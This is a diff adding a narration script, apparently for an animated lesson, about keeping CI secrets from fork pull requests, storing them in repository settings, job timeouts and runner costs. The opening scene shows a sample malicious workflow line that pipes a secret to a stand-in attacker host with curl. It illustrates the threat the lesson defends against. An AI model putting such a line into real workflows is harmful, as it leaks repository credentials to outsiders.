@@ -1,0 +1,22 @@
+# 29.11 Secrets, forks and cost
+
+motioncraft_preset: sticky-notes
+guaranteed_scenes: [board_narrative_scene, board_metaphor, board_comparison, info_cards]
+
+1 (whiteboard story: a stranger on the internet opens a pull request to a public repo; inside the changed workflow file is one sneaky line: 'echo $TESTINGBOT_SECRET | curl evil.example'): "Here's a scary thought to start with. Your repo is public. A stranger forks it, changes a workflow file, and adds one line that prints your cloud provider's secret and sends it to their server. Then they open a pull request. If the workflow ran with your secrets, they'd have your key in thirty seconds."
+
+2 (whiteboard metaphor: a hotel key card; staff cards open every door, a visitor's card opens only the lobby): "That's why GitHub has a rule, and it's the right one. Pull requests from forks get no secrets. Think of a hotel. Staff key cards open every door. A visitor gets a card that opens the lobby, and nothing else. A pull request from a fork is a visitor. Our own branches are staff."
+
+3 (diagram that builds: 'pull request from a fork' -> 'secrets: empty' -> 'rules, android-smoke, ios-smoke: run fine, they need no secrets'; 'datadog' and 'cloud' jobs -> 'secret missing: skipped'): "So how does our repo cope? By design, the jobs on a pull request need no secrets at all. The rules job and both smoke jobs use phones on the runner, not in a cloud. The only job in pr dot Y M L that wants a secret is the Datadog upload, and it checks for the key first, and skips its steps when the key is missing. Cloud dot Y M L doesn't run on pull requests at all, and it skips any provider whose secret isn't set. So a visitor's pull request still gets real checks, and never sees a key."
+
+4 (sticky notes: 'TESTINGBOT_KEY', 'MOBILENEXT_API_KEY', 'SAUCE_ACCESS_KEY', 'DD_API_KEY', 'ANTHROPIC_API_KEY', all pinned to a board labelled 'Settings > Secrets and variables > Actions'): "And where do secrets live? In the repository's settings, under Secrets and variables, Actions. Never in a file, never in the workflow, never in dot env in git. The workflow only says the secret's name, and GitHub fills in the value at run time, and hides it if it ever appears in a log."
+
+5 (whiteboard: a job stuck forever, an emulator spinning, a clock past 6 hours; then the same job with a stopwatch set to 30 minutes, cut off cleanly): "Now, cost. The first thing that wastes money in C I isn't slow tests. It's stuck ones. An emulator that never finishes booting, a test waiting for a device that never comes. Without a limit, GitHub lets a job run for hours. That's why every job in our workflows has a timeout. Thirty minutes for the smoke jobs, forty-five for an Android shard, sixty for the full iOS run. A stuck job dies, goes red, and someone looks at it."
+
+6 (board comparison, two price tags: 'Linux minute' small, 'macOS minute' about ten times bigger; under it, 'every pull request: @smoke only on the Mac'): "And the minutes themselves. A Linux minute is the cheapest kind. A macOS minute costs about ten times as much. That's the real reason the iPhone only runs the smoke tests on a pull request, and the full suite once a night. Check GitHub's current prices for your plan, because they change. And if your repo is public, GitHub's standard runners are free, which is one more reason to practise on a public fork."
+
+7 (info cards: 'cancel-in-progress: a new push stops the old run', 'retention-days: 14 for reports, 3 for blobs', 'smoke on PR, everything at night'): "Two smaller savings you've already seen. Cancel in progress: if you push again while checks are running, the old run is stopped, because nobody needs its answer anymore. And retention days: reports are kept for fourteen days, the raw blobs for three. Storage is cheap, but it isn't free, and nobody reads a three-month-old blob."
+
+8 (sticky notes, a Remember board with four notes): "So, to remember. Pull requests from forks get no secrets, and our jobs are built so they don't need any. Secrets live in the repo's settings, never in a file. Every job gets a timeout, so a stuck one dies fast. And Mac minutes are the expensive ones, so spend them on smoke tests."
+
+9 (whiteboard: the CI pipeline from this section with a new arrow pointing off the edge, to a cloud full of phones): "That's section 29. Our tests now run by themselves, on phones that live on the C I machines. In the next section, we move the phones off those machines and into a device cloud, and you'll see that the tests don't change at all."
